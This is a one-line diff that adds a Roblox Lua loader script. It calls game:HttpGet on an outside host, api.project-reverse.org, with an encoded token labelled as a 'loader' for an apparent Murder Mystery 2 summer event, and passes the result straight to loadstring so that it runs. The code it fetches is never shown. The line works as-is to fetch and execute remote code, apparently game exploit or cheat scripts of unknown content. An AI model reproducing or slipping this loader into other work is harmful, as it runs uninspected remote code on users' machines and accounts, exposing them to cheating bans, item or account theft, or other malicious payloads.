@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6Ijg2MGE4NjgxLTdhNmYtNGE0Zi04YzY5LThmODRiZDI1YzdlOCIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJtbTJzdW1tZXJldmVudCJ9fQ"))()
